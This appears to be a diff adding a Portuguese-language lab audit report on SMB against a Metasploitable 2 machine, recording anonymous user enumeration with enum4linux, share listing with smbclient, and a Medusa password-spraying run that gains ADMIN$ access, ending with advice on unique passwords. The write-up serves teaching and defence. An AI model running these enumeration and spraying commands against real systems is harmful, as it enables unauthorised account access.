@@ -1,0 +1,55 @@
+AUDITORIA SMB - METASPLOITABLE 2
+
+Alvo: 192.168.56.20
+Serviço: Samba 3.0.20-Debian
+Portas: 139 e 445
+Grupo de trabalho: WORKGROUP
+
+Enumeração:
+Comando: enum4linux -U 192.168.56.20
+Resultado: 34 contas identificadas sem autenticação.
+Sessões anônimas permitidas.
+
+Autenticação:
+Comando: smbclient -L //192.168.56.20 -U msfadmin
+Resultado: autenticação bem-sucedida.
+
+Compartilhamentos identificados:
+print$
+tmp
+opt
+IPC$
+ADMIN$
+msfadmin
+
+Conclusão:
+O servidor permite enumeração anônima de usuários e,
+com credenciais válidas, permite listar compartilhamentos SMB.
+
+
+### Password Spraying SMB
+
+**Alvo:** 192.168.56.20  
+**Ferramenta:** Medusa 2.3  
+**Módulo:** smbnt  
+**Técnica:** Password Spraying
+
+**Contas utilizadas:**
+- labsmb1
+- labsmb2
+
+**Senha utilizada:** [senha de teste omitida]
+
+**Comando executado:**
+```bash
+medusa -h 192.168.56.20 -U smb-users.txt -P smb-passwords.txt -M smbnt -t 1
+```
+
+**Resultado:**
+- labsmb1: autenticação bem-sucedida.
+- labsmb2: autenticação bem-sucedida.
+- Ambas apresentaram `SUCCESS (ADMIN$ - Access Allowed)`.
+
+**Conclusão:**
+
+O teste demonstrou que a reutilização de uma mesma senha entre diferentes contas permite que um ataque de Password Spraying obtenha acesso a múltiplas contas com poucas tentativas. A utilização de senhas exclusivas e fortes para cada usuário reduz esse risco.
